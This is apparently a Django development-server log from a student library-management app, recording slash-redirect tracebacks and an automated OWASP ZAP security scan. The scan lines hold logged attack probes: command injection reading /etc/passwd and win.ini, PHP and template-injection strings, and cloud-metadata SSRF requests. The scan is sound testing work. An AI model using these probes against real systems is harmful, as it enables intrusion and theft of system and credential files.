+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 108, in process_response
+    return self.response_redirect_class(self.get_full_path_with_slash(request))
+                                        ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 87, in get_full_path_with_slash
+    raise RuntimeError(
+RuntimeError: You called this URL via POST, but the URL doesn't end in a slash and you have APPEND_SLASH set. Django can't redirect to the slash URL while maintaining POST data. Change your form to point to 127.0.0.1:8000/livros/novo/ (note the trailing slash), or set APPEND_SLASH=False in your Django settings.
+[mascarado] "GET /senha/redefinir/concluido/?class.module.classLoader.DefaultAssertionStatus=nonsense HTTP/1.1" 200 3411
+Internal Server Error: /login
+Traceback (most recent call last):
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\core\handlers\exception.py", line 55, in inner
+    response = get_response(request)
+               ^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\utils\deprecation.py", line 122, in __call__
+    response = self.process_response(request, response)
+               ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 108, in process_response
+    return self.response_redirect_class(self.get_full_path_with_slash(request))
+                                        ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 87, in get_full_path_with_slash
+    raise RuntimeError(
+RuntimeError: You called this URL via POST, but the URL doesn't end in a slash and you have APPEND_SLASH set. Django can't redirect to the slash URL while maintaining POST data. Change your form to point to 127.0.0.1:8000/login/ (note the trailing slash), or set APPEND_SLASH=False in your Django settings.
+[mascarado] "POST /livros/novo HTTP/1.1" 500 79887
+Internal Server Error: /livros/emprestimos/1/devolver
+Traceback (most recent call last):
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\core\handlers\exception.py", line 55, in inner
+    response = get_response(request)
+               ^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\utils\deprecation.py", line 122, in __call__
+    response = self.process_response(request, response)
+               ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 108, in process_response
+    return self.response_redirect_class(self.get_full_path_with_slash(request))
+                                        ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 87, in get_full_path_with_slash
+    raise RuntimeError(
+RuntimeError: You called this URL via POST, but the URL doesn't end in a slash and you have APPEND_SLASH set. Django can't redirect to the slash URL while maintaining POST data. Change your form to point to 127.0.0.1:8000/livros/emprestimos/1/devolver/ (note the trailing slash), or set APPEND_SLASH=False in your Django settings.
+[mascarado] "POST /login HTTP/1.1" 500 79401
+[mascarado] "POST /livros/emprestimos/1/devolver HTTP/1.1" 500 80175
+Internal Server Error: /livros/emprestimos/novo
+Traceback (most recent call last):
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\core\handlers\exception.py", line 55, in inner
+    response = get_response(request)
+               ^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\utils\deprecation.py", line 122, in __call__
+    response = self.process_response(request, response)
+               ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 108, in process_response
+    return self.response_redirect_class(self.get_full_path_with_slash(request))
+                                        ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 87, in get_full_path_with_slash
+    raise RuntimeError(
+RuntimeError: You called this URL via POST, but the URL doesn't end in a slash and you have APPEND_SLASH set. Django can't redirect to the slash URL while maintaining POST data. Change your form to point to 127.0.0.1:8000/livros/emprestimos/novo/ (note the trailing slash), or set APPEND_SLASH=False in your Django settings.
+[mascarado] "GET /senha/redefinir/enviado/?class.module.classLoader.DefaultAssertionStatus=nonsense HTTP/1.1" 200 3583
+[mascarado] "POST /livros/emprestimos/novo HTTP/1.1" 500 80079
+Internal Server Error: /senha/redefinir
+Traceback (most recent call last):
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\core\handlers\exception.py", line 55, in inner
+    response = get_response(request)
+               ^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\utils\deprecation.py", line 122, in __call__
+    response = self.process_response(request, response)
+               ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 108, in process_response
+    return self.response_redirect_class(self.get_full_path_with_slash(request))
+                                        ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 87, in get_full_path_with_slash
+    raise RuntimeError(
+RuntimeError: You called this URL via POST, but the URL doesn't end in a slash and you have APPEND_SLASH set. Django can't redirect to the slash URL while maintaining POST data. Change your form to point to 127.0.0.1:8000/senha/redefinir/ (note the trailing slash), or set APPEND_SLASH=False in your Django settings.
+[mascarado] "POST /senha/redefinir HTTP/1.1" 500 79561
+Internal Server Error: /senha/redefinir/concluido
+Traceback (most recent call last):
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\core\handlers\exception.py", line 55, in inner
+    response = get_response(request)
+               ^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\utils\deprecation.py", line 122, in __call__
+    response = self.process_response(request, response)
+               ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 108, in process_response
+    return self.response_redirect_class(self.get_full_path_with_slash(request))
+                                        ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 87, in get_full_path_with_slash
+    raise RuntimeError(
+RuntimeError: You called this URL via POST, but the URL doesn't end in a slash and you have APPEND_SLASH set. Django can't redirect to the slash URL while maintaining POST data. Change your form to point to 127.0.0.1:8000/senha/redefinir/concluido/ (note the trailing slash), or set APPEND_SLASH=False in your Django settings.
+[mascarado] "POST /senha/redefinir/concluido HTTP/1.1" 500 79721
+Internal Server Error: /senha/redefinir/enviado
+Traceback (most recent call last):
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\core\handlers\exception.py", line 55, in inner
+    response = get_response(request)
+               ^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\utils\deprecation.py", line 122, in __call__
+    response = self.process_response(request, response)
+               ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 108, in process_response
+    return self.response_redirect_class(self.get_full_path_with_slash(request))
+                                        ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 87, in get_full_path_with_slash
+    raise RuntimeError(
+RuntimeError: You called this URL via POST, but the URL doesn't end in a slash and you have APPEND_SLASH set. Django can't redirect to the slash URL while maintaining POST data. Change your form to point to 127.0.0.1:8000/senha/redefinir/enviado/ (note the trailing slash), or set APPEND_SLASH=False in your Django settings.
+[mascarado] "POST /senha/redefinir/enviado HTTP/1.1" 500 79689
+Forbidden (CSRF token missing.): /senha/redefinir/enviado/
+[mascarado] "POST /senha/redefinir/enviado/ HTTP/1.1" 403 2492
+Not Found: /devolver
+[mascarado] "GET /devolver HTTP/1.1" 404 3811
+[mascarado] "GET /livros/?q=%22%3Bprint%28chr%28122%29.chr%2897%29.chr%28112%29.chr%2895%29.chr%28116%29.chr%28111%29.chr%28107%29.chr%28101%29.chr%28110%29%29%3B%24var%3D%22 HTTP/1.1" 200 4019
+Not Found: /editar
+[mascarado] "GET /editar HTTP/1.1" 404 3805
+Not Found: /excluir
+[mascarado] "GET /excluir HTTP/1.1" 404 3808
+[mascarado] "GET /livros/?q=%27%3Bprint%28chr%28122%29.chr%2897%29.chr%28112%29.chr%2895%29.chr%28116%29.chr%28111%29.chr%28107%29.chr%28101%29.chr%28110%29%29%3B%24var%3D%27 HTTP/1.1" 200 4019
+[mascarado] "GET /login HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=%24%7B%40print%28chr%28122%29.chr%2897%29.chr%28112%29.chr%2895%29.chr%28116%29.chr%28111%29.chr%28107%29.chr%28101%29.chr%28110%29%29%7D HTTP/1.1" 200 4004
+Not Found: /senha
+[mascarado] "GET /senha HTTP/1.1" 404 3802
+[mascarado] "GET /senha/redefinir HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=%24%7B%40print%28chr%28122%29.chr%2897%29.chr%28112%29.chr%2895%29.chr%28116%29.chr%28111%29.chr%28107%29.chr%28101%29.chr%28110%29%29%7D%5C HTTP/1.1" 200 4005
+[mascarado] "GET /senha/redefinir/concluido HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=%3Bprint%28chr%28122%29.chr%2897%29.chr%28112%29.chr%2895%29.chr%28116%29.chr%28111%29.chr%28107%29.chr%28101%29.chr%28110%29%29%3B HTTP/1.1" 200 4002
+[mascarado] "GET /senha/redefinir/enviado HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=%22%2Bresponse.write%28861%2C634*199%2C610%29%2B%22 HTTP/1.1" 200 3960
+[mascarado] "GET /livros/?q=%2Bresponse.write%28%7B0%7D*%7B1%7D%29%2B HTTP/1.1" 200 3940
+[mascarado] "GET /livros/?q=response.write%28861%2C634*199%2C610%29 HTTP/1.1" 200 3946
+Not Found: /devolver
+[mascarado] "GET /devolver HTTP/1.1" 404 3811
+Not Found: /editar
+[mascarado] "GET /editar HTTP/1.1" 404 3805
+[mascarado] "GET /livros/?q=cat+%2Fetc%2Fpasswd HTTP/1.1" 200 3930
+Not Found: /excluir
+[mascarado] "GET /excluir HTTP/1.1" 404 3808
+[mascarado] "GET /livros/?q=ZAP%26cat+%2Fetc%2Fpasswd%26 HTTP/1.1" 200 3943
+[mascarado] "GET /login HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=ZAP%3Bcat+%2Fetc%2Fpasswd%3B HTTP/1.1" 200 3935
+Not Found: /senha
+[mascarado] "GET /senha HTTP/1.1" 404 3802
+[mascarado] "GET /senha/redefinir HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=ZAP%22%26cat+%2Fetc%2Fpasswd%26%22 HTTP/1.1" 200 3955
+[mascarado] "GET /senha/redefinir/concluido HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/enviado HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=ZAP%22%3Bcat+%2Fetc%2Fpasswd%3B%22 HTTP/1.1" 200 3947
+[mascarado] "GET /livros/?q=ZAP%27%26cat+%2Fetc%2Fpasswd%26%27 HTTP/1.1" 200 3955
+[mascarado] "GET /livros/?q=ZAP%27%3Bcat+%2Fetc%2Fpasswd%3B%27 HTTP/1.1" 200 3947
+[mascarado] "GET /livros/?q=type+%25SYSTEMROOT%25%5Cwin.ini HTTP/1.1" 200 3940
+[mascarado] "GET /livros/?q=ZAP%26type+%25SYSTEMROOT%25%5Cwin.ini HTTP/1.1" 200 3948
+[mascarado] "GET /livros/?q=ZAP%7Ctype+%25SYSTEMROOT%25%5Cwin.ini HTTP/1.1" 200 3944
+[mascarado] "GET /livros/?q=ZAP%22%26type+%25SYSTEMROOT%25%5Cwin.ini%26%22 HTTP/1.1" 200 3965
+[mascarado] "GET /livros/?q=ZAP%22%7Ctype+%25SYSTEMROOT%25%5Cwin.ini HTTP/1.1" 200 3950
+[mascarado] "GET /livros/?q=ZAP%27%26type+%25SYSTEMROOT%25%5Cwin.ini%26%27 HTTP/1.1" 200 3965
+[mascarado] "GET /livros/?q=ZAP%27%7Ctype+%25SYSTEMROOT%25%5Cwin.ini HTTP/1.1" 200 3950
+[mascarado] "GET /livros/?q=get-help HTTP/1.1" 200 3923
+[mascarado] "GET /livros/?q=ZAP%3Bget-help HTTP/1.1" 200 3927
+[mascarado] "GET /livros/?q=ZAP%22%3Bget-help HTTP/1.1" 200 3933
+[mascarado] "GET /livros/?q=ZAP%27%3Bget-help HTTP/1.1" 200 3933
+[mascarado] "GET /livros/?q=ZAP%3Bget-help+%23 HTTP/1.1" 200 3929
+Not Found: /devolver
+[mascarado] "GET /devolver HTTP/1.1" 404 3811
+[mascarado] "GET /livros/?q=%22%27 HTTP/1.1" 200 3927
+Not Found: /editar
+[mascarado] "GET /editar HTTP/1.1" 404 3805
+Not Found: /excluir
+[mascarado] "GET /excluir HTTP/1.1" 404 3808
+[mascarado] "GET /livros/?q=%3C%21-- HTTP/1.1" 200 3922
+[mascarado] "GET /login HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=%5D%5D%3E HTTP/1.1" 200 3921
+Not Found: /senha
+[mascarado] "GET /senha HTTP/1.1" 404 3802
+[mascarado] "GET /senha/redefinir HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/concluido HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/enviado HTTP/1.1" 301 0
+Not Found: /devolver
+[mascarado] "GET /devolver HTTP/1.1" 404 3811
+Not Found: /editar
+[mascarado] "GET /editar HTTP/1.1" 404 3805
+Not Found: /excluir
+[mascarado] "GET /excluir HTTP/1.1" 404 3808
+[mascarado] "GET /login HTTP/1.1" 301 0
+Not Found: /senha
+[mascarado] "GET /senha HTTP/1.1" 404 3802
+[mascarado] "GET /senha/redefinir HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/concluido HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/enviado HTTP/1.1" 301 0
+Not Found: /devolver
+[mascarado] "GET /devolver HTTP/1.1" 404 3811
+Not Found: /editar
+[mascarado] "GET /editar HTTP/1.1" 404 3805
+Not Found: /excluir
+[mascarado] "GET /excluir HTTP/1.1" 404 3808
+[mascarado] "GET /login HTTP/1.1" 301 0
+Not Found: /senha
+[mascarado] "GET /senha HTTP/1.1" 404 3802
+[mascarado] "GET /senha/redefinir HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/concluido HTTP/1.1" 301 0
+[mascarado] "GET /senha/redefinir/enviado HTTP/1.1" 301 0
+Not Found: /devolver
+[mascarado] "GET /devolver HTTP/1.1" 404 3811
+Invalid HTTP_HOST header: '169.254.169.254'. You may need to add '169.254.169.254' to ALLOWED_HOSTS.
+Traceback (most recent call last):
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\core\handlers\exception.py", line 55, in inner
+    response = get_response(request)
+               ^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\utils\deprecation.py", line 119, in __call__
+    response = self.process_request(request)
+               ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 48, in process_request
+    host = request.get_host()
+           ^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\http\request.py", line 203, in get_host
+    raise DisallowedHost(msg)
+django.core.exceptions.DisallowedHost: Invalid HTTP_HOST header: '169.254.169.254'. You may need to add '169.254.169.254' to ALLOWED_HOSTS.
+Not Found: /editar
+[mascarado] "GET /latest/meta-data/ HTTP/1.1" 400 78239
+[mascarado] "GET /editar HTTP/1.1" 404 3805
+[mascarado] "GET /livros/?q=zj+5916*2924+zj HTTP/1.1" 200 3930
+Not Found: /excluir
+[mascarado] "GET /excluir HTTP/1.1" 404 3808
+Invalid HTTP_HOST header: 'aws.zaproxy.org'. You may need to add 'aws.zaproxy.org' to ALLOWED_HOSTS.
+Traceback (most recent call last):
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\core\handlers\exception.py", line 55, in inner
+    response = get_response(request)
+               ^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\utils\deprecation.py", line 119, in __call__
+    response = self.process_request(request)
+               ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 48, in process_request
+    host = request.get_host()
+           ^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\http\request.py", line 203, in get_host
+    raise DisallowedHost(msg)
+django.core.exceptions.DisallowedHost: Invalid HTTP_HOST header: 'aws.zaproxy.org'. You may need to add 'aws.zaproxy.org' to ALLOWED_HOSTS.
+[mascarado] "GET /login HTTP/1.1" 301 0
+[mascarado] "GET /latest/meta-data/ HTTP/1.1" 400 78239
+[mascarado] "GET /livros/?q=zj%7B6078*6750%7Dzj HTTP/1.1" 200 3930
+Not Found: /senha
+[mascarado] "GET /senha HTTP/1.1" 404 3802
+[mascarado] "GET /senha/redefinir HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=zj%24%7B6348*5629%7Dzj HTTP/1.1" 200 3931
+Invalid HTTP_HOST header: '169.254.169.254'. You may need to add '169.254.169.254' to ALLOWED_HOSTS.
+Traceback (most recent call last):
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\core\handlers\exception.py", line 55, in inner
+    response = get_response(request)
+               ^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\utils\deprecation.py", line 119, in __call__
+    response = self.process_request(request)
+               ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 48, in process_request
+    host = request.get_host()
+           ^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\http\request.py", line 203, in get_host
+    raise DisallowedHost(msg)
+django.core.exceptions.DisallowedHost: Invalid HTTP_HOST header: '169.254.169.254'. You may need to add '169.254.169.254' to ALLOWED_HOSTS.
+[mascarado] "GET /computeMetadata/v1/ HTTP/1.1" 400 78397
+[mascarado] "GET /senha/redefinir/concluido HTTP/1.1" 301 0
+[mascarado] "GET /livros/?q=zj%23%7B8251*9149%7Dzj HTTP/1.1" 200 3931
+[mascarado] "GET /senha/redefinir/enviado HTTP/1.1" 301 0
+Invalid HTTP_HOST header: 'metadata.google.internal'. You may need to add 'metadata.google.internal' to ALLOWED_HOSTS.
+Traceback (most recent call last):
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\core\handlers\exception.py", line 55, in inner
+    response = get_response(request)
+               ^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\utils\deprecation.py", line 119, in __call__
+    response = self.process_request(request)
+               ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 48, in process_request
+    host = request.get_host()
+           ^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\http\request.py", line 203, in get_host
+    raise DisallowedHost(msg)
+django.core.exceptions.DisallowedHost: Invalid HTTP_HOST header: 'metadata.google.internal'. You may need to add 'metadata.google.internal' to ALLOWED_HOSTS.
+[mascarado] "GET /computeMetadata/v1/ HTTP/1.1" 400 78532
+[mascarado] "GET /livros/?q=zj%7B%237464*4097%7Dzj HTTP/1.1" 200 3931
+Invalid HTTP_HOST header: '169.254.169.254'. You may need to add '169.254.169.254' to ALLOWED_HOSTS.
+Traceback (most recent call last):
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\core\handlers\exception.py", line 55, in inner
+    response = get_response(request)
+               ^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\utils\deprecation.py", line 119, in __call__
+    response = self.process_request(request)
+               ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 48, in process_request
+    host = request.get_host()
+           ^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\http\request.py", line 203, in get_host
+    raise DisallowedHost(msg)
+django.core.exceptions.DisallowedHost: Invalid HTTP_HOST header: '169.254.169.254'. You may need to add '169.254.169.254' to ALLOWED_HOSTS.
+[mascarado] "GET /opc/v1/instance/ HTTP/1.1" 400 78228
+[mascarado] "GET /livros/?q=zj%7B%402463*9629%7Dzj HTTP/1.1" 200 3931
+Invalid HTTP_HOST header: 'metadata.oraclecloud.com'. You may need to add 'metadata.oraclecloud.com' to ALLOWED_HOSTS.
+Traceback (most recent call last):
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\core\handlers\exception.py", line 55, in inner
+    response = get_response(request)
+               ^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\utils\deprecation.py", line 119, in __call__
+    response = self.process_request(request)
+               ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 48, in process_request
+    host = request.get_host()
+           ^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\http\request.py", line 203, in get_host
+    raise DisallowedHost(msg)
+django.core.exceptions.DisallowedHost: Invalid HTTP_HOST header: 'metadata.oraclecloud.com'. You may need to add 'metadata.oraclecloud.com' to ALLOWED_HOSTS.
+[mascarado] "GET /opc/v1/instance/ HTTP/1.1" 400 78363
+[mascarado] "GET /livros/?q=zj%7B%7B7069*4702%7D%7Dzj HTTP/1.1" 200 3932
+Invalid HTTP_HOST header: '100.100.100.200'. You may need to add '100.100.100.200' to ALLOWED_HOSTS.
+Traceback (most recent call last):
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\core\handlers\exception.py", line 55, in inner
+    response = get_response(request)
+               ^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\utils\deprecation.py", line 119, in __call__
+    response = self.process_request(request)
+               ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 48, in process_request
+    host = request.get_host()
+           ^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\http\request.py", line 203, in get_host
+    raise DisallowedHost(msg)
+django.core.exceptions.DisallowedHost: Invalid HTTP_HOST header: '100.100.100.200'. You may need to add '100.100.100.200' to ALLOWED_HOSTS.
+[mascarado] "GET /livros/?q=zj%7B%7B%3D2540*2880%7D%7Dzj HTTP/1.1" 200 3933
+[mascarado] "GET /latest/meta-data/ HTTP/1.1" 400 78239
+Invalid HTTP_HOST header: 'alibaba.zaproxy.org'. You may need to add 'alibaba.zaproxy.org' to ALLOWED_HOSTS.
+Traceback (most recent call last):
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\core\handlers\exception.py", line 55, in inner
+    response = get_response(request)
+               ^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\utils\deprecation.py", line 119, in __call__
+    response = self.process_request(request)
+               ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 48, in process_request
+    host = request.get_host()
+           ^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\http\request.py", line 203, in get_host
+    raise DisallowedHost(msg)
+django.core.exceptions.DisallowedHost: Invalid HTTP_HOST header: 'alibaba.zaproxy.org'. You may need to add 'alibaba.zaproxy.org' to ALLOWED_HOSTS.
+[mascarado] "GET /latest/meta-data/ HTTP/1.1" 400 78299
+[mascarado] "GET /livros/?q=zj%3C%25%3D8335*8314%25%3Ezj HTTP/1.1" 200 3939
+Invalid HTTP_HOST header: '169.254.169.254'. You may need to add '169.254.169.254' to ALLOWED_HOSTS.
+Traceback (most recent call last):
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\core\handlers\exception.py", line 55, in inner
+    response = get_response(request)
+               ^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\utils\deprecation.py", line 119, in __call__
+    response = self.process_request(request)
+               ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\middleware\common.py", line 48, in process_request
+    host = request.get_host()
+           ^^^^^^^^^^^^^^^^^^
+  File "C:\Users\anaju\Documents\Documentos\TCC_anajuliavpac\chatgpt\P3\biblioteca_online\.venv\Lib\site-packages\django\http\request.py", line 203, in get_host
+    raise DisallowedHost(msg)
+django.core.exceptions.DisallowedHost: Invalid HTTP_HOST header: '169.254.169.254'. You may need to add '169.254.169.254' to ALLOWED_HOSTS.
+[mascarado] "GET /metadata/instance HTTP/1.1" 400 78366
